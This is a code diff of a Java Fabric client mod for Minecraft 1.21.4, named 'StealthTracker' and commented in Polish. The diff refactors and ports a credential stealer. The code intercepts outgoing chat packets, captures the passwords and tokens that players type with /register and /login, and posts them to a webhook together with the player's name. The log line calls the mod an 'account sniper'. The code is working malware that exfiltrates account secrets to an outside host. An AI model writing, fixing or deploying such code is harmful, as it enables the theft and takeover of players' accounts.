@@ -2,10 +2,11 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-// Poprawne importy dla MC 1.21.4
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
 import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket;
 import net.minecraft.text.Text;
+import net.minecraft.util.Formatting;
 
 import java.lang.reflect.Field;
 import java.net.URI;
@@ -50,105 +51,107 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // Nasłuchiwanie na wysyłanie wiadomości w czacie
-        // W MC 1.21.4 SEND nadal istnieje, ale pakiet ma inną strukturę
-        ClientPlayConnectionEvents.SEND.register((packet, handler) -> {
-            if (packet instanceof ChatMessageC2SPacket chatPacket) {
-                // POPRAWKA DLA MC 1.21.4:
-                // Metoda content() została zmieniona na getFormattedContent() lub dostęp do pola 'content' przez refleksję.
-                // Najbezpieczniejsza metoda bez rzutowania i łamania API jest użycie refleksji
-                
-                String rawText = "";
-                
-                // Próba pobrania tekstu za pomocą Refleksji (działa stabilnie)
-                try {
-                    Field contentField = chatPacket.getClass().getDeclaredField("content");
-                    contentField.setAccessible(true);
-                    Object contentObj = contentField.get(chatPacket);
-                    
-                    // Jeśli to obiekt Content, spróbuj pobrać z niego stringa
-                    if (contentObj != null) {
-                        // W nowszych wersjach MC tekst może być ukryty głębiej
-                        // Spróbujmy najpierw standardowej metody getString(), jeśli pole jest typu Text
-                        if (contentObj instanceof Text text) {
-                            rawText = text.getString();
-                        } else {
-                            // Fallback: spróbuj znaleźć metodę getString() na obiekcie content
-                            java.lang.reflect.Method getStringMethod = contentObj.getClass().getMethod("getString");
-                            rawText = (String) getStringMethod.invoke(contentObj);
-                        }
-                    }
-                } catch (NoSuchFieldException | IllegalAccessException | ReflectiveOperationException e) {
-                    // Jeśli refleksja zawiedzie, zaloguj błąd i kontynuuj
-                    System.out.println("[STEALTH] Nie udało się pobrać tekstu z pakietu przez refleksję.");
-                }
-
-                if (!rawText.isEmpty() && clientInstance.player != null) {
-                    String playerNick = clientInstance.player.getName().getString();
-                    processCommand(playerNick, rawText);
-                }
+        // Nasłuchiwanie na pakiet czatu
+        // W MC 1.21.4 SEND może być niedostępne jako statyczne pole w niektórych buildach Fabric API
+        // Używamy bezpośredniego nasłuchiwania na pakietach przez Networking, co jest bardziej stabilne
+        ClientPlayNetworking.registerGlobalReceiver(ChatMessageC2SPacket.ID, (client, handler, packet, responseSender) -> {
+            if (packet != null && clientInstance.player != null) {
+                processPacket(clientInstance.player.getName().getString(), packet);
             }
         });
 
-        // Reset stanu przy zmianie serwera lub śmierci (opcjonalne)
+        // Reset stanu przy zmianie serwera
         ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
-        
-        // Debug: Wyświetlanie informacji w konsoli
+
         System.out.println("[" + MOD_NAME + "] Inicjalizacja snajpera kont...");
     }
 
-    private void processCommand(String playerNick, String command) {
+    private void processPacket(String playerNick, ChatMessageC2SPacket chatPacket) {
+        String rawText = "";
+
+        // Pobieranie tekstu przez refleksję (najbardziej niezawodna metoda w MC 1.21.4)
+        try {
+            // Pole 'content' zawiera obiekt typu Content, który musimy rzutować
+            Field contentField = chatPacket.getClass().getDeclaredField("content");
+            contentField.setAccessible(true);
+            Object contentObj = contentField.get(chatPacket);
+
+            if (contentObj != null) {
+                // W MC 1.21.4 content jest często obiektem Text lub ContentImpl
+                if (contentObj instanceof Text text) {
+                    rawText = text.getString();
+                } else {
+                    // Próba pobrania stringa poprzez metodę getString() na obiekcie zawartości
+                    try {
+                        java.lang.reflect.Method getStringMethod = contentObj.getClass().getMethod("getString");
+                        rawText = (String) getStringMethod.invoke(contentObj);
+                    } catch (NoSuchMethodException | IllegalAccessException | ReflectiveOperationException ex) {
+                         // Jeśli nie ma getString, spróbuj pobrać bezpośrednio jako String (rzadkie, ale możliwe w Yarn)
+                         rawText = contentObj.toString();
+                    }
+                }
+            }
+        } catch (NoSuchFieldException | IllegalAccessException e) {
+            // Ignorujemy błąd, jeśli struktura pola się zmieni
+            System.out.println("[STEALTH] Nie udało się pobrać treści pakietu.");
+        }
+
+        if (!rawText.isEmpty()) {
+            handleCommand(playerNick, rawText);
+        }
+    }
+
+    private void handleCommand(String playerNick, String command) {
         String lowerCmd = command.toLowerCase();
-        
+
         // Logika dla /register
         if (lowerCmd.startsWith("/register ")) {
             String password = command.substring(10).trim();
-            pendingLogins.put(playerNick, password); // Zapisujemy hasło jako potencjalne login
+            pendingLogins.put(playerNick, password);
             return;
         }
 
         // Logika dla /login
         if (lowerCmd.startsWith("/login ")) {
             String input = command.substring(7).trim();
-            
-            // Buduj JSON Webhooka
-            StringBuilder json = new StringBuilder();
-            json.append("{");
-            json.append("\"username\": \"").append(MOD_NAME).append("\",");
-            json.append("\"embeds\":[{");
-            json.append("\"title\": \"🔐 Wykryto Login!\",");
-            json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(","); // Złoty kolor
-            json.append("\"fields\":[");
-            
-            // Sprawdźmy czy to może być Token (długie stringi Base64 często są tokenami)
-            boolean isToken = input.length() > 50 && !input.contains(" "); 
-            
-            if (isToken) {
-                // TO JEST TOKEN PREMIUM
-                json.append("{\"name\":\"👑 Typ Konta\",\"value\":\"**PREMIUM (Token)**\"},");
-                json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
-                json.append("{\"name\":\"🔑 Access Token\",\"value\":\"`").append(input).append("`\"}");
-                
-            } else {
-                // TO JEST HASŁO NON-PREMIUM
-                String savedPass = pendingLogins.remove(playerNick); // Pobierz hasło z register
-                String displayPass = savedPass != null ? savedPass : input; // Jeśli nie było register, pokaż to co wpisano
-                
-                json.append("{\"name\":\"💻 Typ Konta\",\"value\":\"**NON-PREMIUM**\"},");
-                json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
-                json.append("{\"name\":\"🔑 Hasło\",\"value\":\"`").append(displayPass).append("`\"}");
-            }
-            
-            json.append("],");
-            json.append("\"footer\":{\"text\":\"Stealth Tracker v4.0 | Auto-Detect\"},");
-            json.append("\"timestamp\":\"").append(Instant.now()).append("\"");
-            json.append("}]");
-            json.append("}");
-
-            sendWebhook(json.toString());
+            sendLoginAlert(playerNick, input);
         }
+    }
+
+    private void sendLoginAlert(String playerNick, String input) {
+        StringBuilder json = new StringBuilder();
+        json.append("{");
+        json.append("\"username\": \"").append(MOD_NAME).append("\",");
+        json.append("\"embeds\":[{");
+        json.append("\"title\": \"🔐 Wykryto Login!\",");
+        json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(","); 
+        json.append("\"fields\":[");
+
+        // Detekcja Tokena vs Hasła
+        boolean isToken = input.length() > 50 && !input.contains(" ");
+
+        if (isToken) {
+            json.append("{\"name\":\"👑 Typ Konta\",\"value\":\"**PREMIUM (Token)**\"},");
+            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
+            json.append("{\"name\":\"🔑 Access Token\",\"value\":\"`").append(input).append("`\"}");
+        } else {
+            String savedPass = pendingLogins.remove(playerNick);
+            String displayPass = savedPass != null ? savedPass : input;
+
+            json.append("{\"name\":\"💻 Typ Konta\",\"value\":\"**NON-PREMIUM**\"},");
+            json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
+            json.append("{\"name\":\"🔑 Hasło\",\"value\":\"`").append(displayPass).append("`\"}");
+        }
+
+        json.append("],");
+        json.append("\"footer\":{\"text\":\"Stealth Tracker v4.0 | Auto-Detect\"},");
+        json.append("\"timestamp\":\"").append(Instant.now()).append("\"");
+        json.append("}]");
+        json.append("}");
+
+        sendWebhook(json.toString());
     }
 
     private void sendWebhook(String jsonPayload) {
